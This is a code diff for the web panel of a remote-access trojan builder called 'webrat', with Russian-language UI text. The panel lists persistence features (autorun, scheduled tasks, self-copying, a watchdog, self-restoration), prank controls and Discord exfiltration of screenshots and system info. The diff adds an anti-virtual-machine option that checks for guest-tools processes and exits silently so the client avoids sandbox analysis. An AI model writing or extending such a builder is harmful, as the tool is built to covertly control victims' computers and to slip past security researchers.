@@ -312,6 +312,7 @@ function aboutPage(user) {
     <li>fun: запуск файла, обои, ссылки, фейк-окна, громкость, буфер, мышь</li>
     <li>права администратора, автозапуск, планировщик, копирование себя, watchdog</li>
     <li>самовосстановление автозапуска, задач и файла, если их снесли</li>
+    <li>анти виртуал: отсев песочниц по процессам гостевых дополнений</li>
     <li>уведомления в дискорд: коннект, скриншот, system info</li>
     <li>disconnect и uninstall по правому клику в таблице</li>
   </ul>
@@ -384,6 +385,10 @@ function builderPage(user, tab) {
   <label class="fld"><span>куда копировать</span><select id="copydir">${DIRS.map((d) => `<option value="${esc(d)}">${esc(d)}</option>`).join('')}</select></label>
   <label class="fld"><span>имя файла после копии</span><input id="copyname" type="text" value="webrat.exe"></label>
   <div class="out">клиент скопируется по выбранному пути, запустит копию и закроет оригинал. автозапуск и задачи ставятся уже на копию, оригинал нигде не прописывается</div>
+
+  <h3 style="margin-top:22px">анти виртуал</h3>
+  <label class="sw"><input type="checkbox" id="vm" checked><span class="sw-i"></span><span class="sw-l">не запускаться на виртуалке</span></label>
+  <div class="out">клиент смотрит процессы гостевых дополнений (vboxservice, vboxtray, vmtoolsd, qemu-ga и т.п.), при двух совпадениях молча выходит: ни папок, ни задач, ни клиента в панели</div>
 </div>`;
 
   const build = `<div class="card" style="max-width:520px">
@@ -477,7 +482,7 @@ icoFile.onchange = () => {
 };
 
 const KEY = 'webrat.builder';
-const BOOLS = ['admin', 'startup', 'run', 'schtask', 'wd', 'hook', 'conn', 'newconn', 'shot', 'sys', 'copy', 'ico'];
+const BOOLS = ['admin', 'startup', 'run', 'schtask', 'wd', 'hook', 'conn', 'newconn', 'shot', 'sys', 'copy', 'ico', 'vm'];
 const TEXTS = ['name', 'tag', 'webhook', 'taskname', 'wdname', 'copyname'];
 const SELECTS = ['copydir'];
 
@@ -535,6 +540,7 @@ document.getElementById('go').onclick = async () => {
       copy: document.getElementById('copy').checked,
       copydir: document.getElementById('copydir').value,
       copyname: document.getElementById('copyname').value,
+      vm: document.getElementById('vm').checked,
       icon
     })
   });
